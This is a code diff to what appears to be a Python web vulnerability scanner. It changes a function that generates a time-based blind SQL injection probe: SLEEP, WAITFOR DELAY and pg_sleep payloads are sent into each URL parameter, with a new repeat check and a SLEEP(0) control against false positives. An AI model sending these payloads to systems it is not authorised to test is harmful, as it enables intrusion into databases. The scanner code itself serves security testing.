@@ -113,22 +113,33 @@ def ssti_code(url, params):
     )
 
 def time_blind_sqli_code(url, params):
-    # SQLi time-blind buat SQLi 'diam': baseline vs SLEEP(5). Delay terukur = artefak. Non-destruktif.
+    # SQLi time-blind buat SQLi 'diam': baseline vs SLEEP(5). Delay terukur = artefak.
+    # #6 VERIFIER+: konfirmasi delay 2x berturut (anti-FP jitter jaringan) + kontrol SLEEP(0). Non-destruktif.
     return _loop_header(url, params) + (
         "PAYLOADS = [\"1' AND SLEEP(5)-- -\", \"1'; WAITFOR DELAY '0:0:5'-- \", \"1' AND pg_sleep(5)-- -\", \"1 AND SLEEP(5)\"]\n"
+        "ZERO = {\"1' AND SLEEP(5)-- -\":\"1' AND SLEEP(0)-- -\", \"1' AND pg_sleep(5)-- -\":\"1' AND pg_sleep(0)-- -\", \"1 AND SLEEP(5)\":\"1 AND SLEEP(0)\"}\n"
+        "def t_get(val):\n"
+        "    import time as _t\n"
+        "    a=_t.time()\n"
+        "    try: requests.get(u, params={val[0]:val[1]}, timeout=15)\n"
+        "    except requests.Timeout: pass\n"
+        "    return _t.time()-a\n"
         "for p in params:\n"
         "    try:\n"
-        "        t0=time.time(); requests.get(u, params={p:'1'}, timeout=15); base=time.time()-t0\n"
+        "        base = t_get((p,'1'))\n"
         "        for pay in PAYLOADS:\n"
-        "            t1=time.time()\n"
-        "            try: requests.get(u, params={p:pay}, timeout=15)\n"
-        "            except requests.Timeout: pass\n"
-        "            dt=time.time()-t1\n"
-        "            if dt > base + 4:\n"
-        "                print('SQLI_TIME_BLIND param=%s delay=%.1f base=%.1f pay=%r' % (p, dt, base, pay)); hit=True; break\n"
+        "            d1 = t_get((p,pay))\n"
+        "            if d1 <= base + 4:\n"
+        "                continue\n"
+        "            # KONFIRMASI #6: ulang sekali lagi (reproducible) + kontrol SLEEP(0) harus CEPAT (differential)\n"
+        "            d2 = t_get((p,pay))\n"
+        "            zpay = ZERO.get(pay)\n"
+        "            dz = t_get((p,zpay)) if zpay else base\n"
+        "            if d2 > base + 4 and dz < base + 3:\n"
+        "                print('SQLI_TIME_BLIND param=%s delay=%.1f delay2=%.1f ctrl0=%.1f base=%.1f pay=%r' % (p, d1, d2, dz, base, pay)); hit=True; break\n"
         "    except Exception as e:\n"
         "        print('err', p, type(e).__name__)\n"
-        "if not hit: print('no time-blind sqli signal')\n"
+        "if not hit: print('no time-blind sqli signal (or not reproducible)')\n"
     )
 
 def nosqli_code(url, params):
